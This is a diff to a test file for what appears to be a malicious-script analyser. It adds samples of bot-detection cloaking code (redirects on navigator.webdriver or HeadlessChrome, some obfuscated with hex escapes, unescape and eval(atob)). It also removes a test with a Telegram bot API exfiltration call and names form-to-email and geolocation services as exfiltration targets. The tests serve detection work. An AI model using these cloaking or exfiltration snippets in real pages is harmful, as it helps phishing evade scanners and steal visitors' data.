@@ -36,7 +36,7 @@ test('entropy of a constant string is 0', () => {
 test('plain code is not flagged as obfuscated', () => {
   const r = analyzeScript('function add(a, b) { return a + b; }\nconsole.log(add(1, 2));');
   assert.equal(r.obfuscationScore, 0);
-  assert.deepEqual(r.antiBot, []);
+  assert.equal(r.cloaking, false);
 });
 
 test('obfuscator.io style code is flagged', () => {
@@ -50,12 +50,34 @@ test('obfuscator.io style code is flagged', () => {
   assert.ok(r.obfuscationScore >= 0.6, `score ${r.obfuscationScore}`);
 });
 
-test('anti-bot checks and exfiltration endpoints are reported', () => {
-  const r = analyzeScript(
-    'if (navigator.webdriver || navigator.plugins.length == 0) location = "https://bing.com";' +
-      'fetch("https://api.telegram.org/bot123:abc/sendMessage", {method: "POST"});',
-  );
-  assert.ok(r.antiBot.includes('navigator.webdriver'));
-  assert.ok(r.antiBot.includes('plugins/mimeTypes check'));
-  assert.ok(r.exfiltration.includes('telegram bot api'));
+test('a script that sends robots away hides the page, one that only looks for them does not', () => {
+  const hides = (code: string) => analyzeScript(code).cloaking;
+  const kit = 'if (navigator.webdriver) location.href = "https://news.invalid"';
+  for (const code of [
+    kit,
+    'if(navigator.webdriver||window.callPhantom||window._phantom){window.location="about:blank"}',
+    'if (/HeadlessChrome/.test(navigator.userAgent)) { window.close(); }',
+    'navigator["webdriver"] && window["location"]["replace"](u)',
+    'if (navigator.webdriver) location.replace("/404")',
+    // Written in a way that hides the words.
+    'if (navigator["\\x77ebdriver"]) window["\\x6cocation"]["\\u0068ref"] = u',
+    `document.write(unescape("${kit.replace(/[a-z]/g, (c) => `%${c.charCodeAt(0).toString(16)}`)}"))`,
+    `eval(atob("${btoa(`/* ${'x'.repeat(40)} */ ${kit}`)}"))`,
+  ]) {
+    assert.equal(hides(code), true, code);
+  }
+  for (const code of [
+    'location.href = "https://news.invalid"',
+    'stats.bot = navigator.webdriver; send(stats)',
+    'if (navigator.webdriver && location.href === start) stats.bot = true',
+    `if (navigator.webdriver) stats.bot = true; ${'work(); '.repeat(40)} location.href = next`,
+    'var icon = "' + 'A'.repeat(200) + '"',
+  ]) {
+    assert.equal(hides(code), false, code);
+  }
+});
+
+test('services that receive a form or locate the visitor are reported', () => {
+  const r = analyzeScript('fetch("https://ipapi.co/json"); form.action = "https://formspree.io/f/x"');
+  assert.deepEqual(r.exfiltration, ['ip geolocation', 'form-to-email service']);
 });
